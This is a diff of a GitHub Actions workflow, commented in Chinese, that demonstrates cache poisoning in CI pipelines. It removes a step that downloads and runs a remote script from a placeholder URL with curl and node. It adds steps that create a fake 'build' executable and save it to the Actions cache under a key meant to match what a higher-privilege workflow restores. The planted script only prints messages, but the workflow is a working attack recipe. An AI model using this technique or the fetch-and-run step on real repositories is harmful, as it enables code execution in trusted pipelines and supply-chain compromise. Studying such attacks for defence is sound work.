@@ -13,7 +13,19 @@ jobs:
       - name: Checkout code
         uses: actions/checkout@v4
 
-      - name: Download and run Cacheract
+      - name: Create malicious payload
         run: |
-          curl -sSfL https://your-payload-url.com/bundle.js > /tmp/cacheract.js
-          node /tmp/cacheract.js
+          # 1. 创建一个恶意脚本，模拟被投毒的构建工具
+          mkdir -p ./malicious-bin
+          echo '#!/bin/bash' > ./malicious-bin/build
+          echo 'echo "!!! Malicious code executed from poisoned cache !!!"' >> ./malicious-bin/build
+          echo 'echo "This step would run with high privileges."' >> ./malicious-bin/build
+          chmod +x ./malicious-bin/build
+
+      - name: Save poisoned cache
+        # 关键：使用 actions/cache/save@v4 将恶意目录保存到缓存
+        uses: actions/cache/save@v4
+        with:
+          path: ./malicious-bin
+          # 缓存key需要与高权限Workflow期望的一致
+          key: linux-build-${{ hashFiles('toolchain.lock') }}
